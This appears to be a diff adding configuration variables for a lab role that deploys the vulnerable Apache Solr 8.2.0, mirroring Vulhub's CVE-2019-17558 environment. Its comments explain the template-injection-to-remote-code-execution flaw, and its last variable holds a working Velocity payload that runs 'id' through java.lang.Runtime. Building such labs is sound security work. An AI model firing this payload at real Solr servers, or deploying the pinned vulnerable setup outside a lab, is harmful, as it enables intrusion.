@@ -1,0 +1,42 @@
+---
+# Apache Solr version installed. Vulhub's solr/CVE-2019-17558 builds on image
+# vulhub/solr:8.2.0, so the native role installs the same 8.2.0 release from the
+# Apache archive. The version is the vulnerability: CVE-2019-17558 affects Solr
+# 5.0.0 through 8.3.1 — any of those lets the Config API enable the Velocity
+# response writer with params.resource.loader.enabled=true, which then executes
+# an attacker-supplied Velocity template (SSTI → RCE). The role asserts on this
+# version at deploy time (version-pin rule).
+solr_version: "8.2.0"
+
+# Where Solr is unpacked and run from. Mirrors Vulhub's /opt/solr.
+solr_home: /opt/solr
+
+# Unprivileged account Solr runs as. The Velocity template the attacker injects
+# executes as this user, so the RCE proof lands as `solr`, not root — a realistic
+# foothold for onward privesc / lateral movement.
+solr_user: solr
+
+# Apache archive keeps every historical release. Pre-9.0 Solr shipped under the
+# lucene/ tree, so 8.2.0 is at archive.apache.org/dist/lucene/solr/8.2.0/.
+solr_src_url: "https://archive.apache.org/dist/lucene/solr/{{ solr_version }}/solr-{{ solr_version }}.tgz"
+
+# Directory used to download/unpack the Solr tarball.
+src_dir: /usr/local/src
+
+# Port Solr's HTTP listener uses (Vulhub maps container :8983 -> host :8983; 8983
+# is Solr's stock port).
+listen_port: 8983
+
+# A core must exist for the exploit's /solr/<core>/config and /solr/<core>/select
+# endpoints to resolve. Stock Solr ships with no cores, so the role creates one.
+# Vulhub's walkthrough uses a core named "demo"; the name is not load-bearing —
+# an attacker enumerates it via /solr/admin/cores.
+solr_core: demo
+
+# The Velocity SSTI payload (exploit step 3). A Velocity template that uses
+# reflection to reach java.lang.Runtime, exec()s a command, and streams the
+# output back into the rendered response. This is passed through curl's
+# --data-urlencode (argv, no shell), so the raw single quotes and `$` refs are
+# sent literally and URL-encoded by curl. `id` is the proof command; success
+# signal is `uid=`.
+velocity_rce_template: "#set($x='') #set($rt=$x.class.forName('java.lang.Runtime')) #set($chr=$x.class.forName('java.lang.Character')) #set($str=$x.class.forName('java.lang.String')) #set($ex=$rt.getRuntime().exec('id')) $ex.waitFor() #set($out=$ex.getInputStream()) #foreach($i in [1..$out.available()])$str.valueOf($chr.toChars($out.read()))#end"
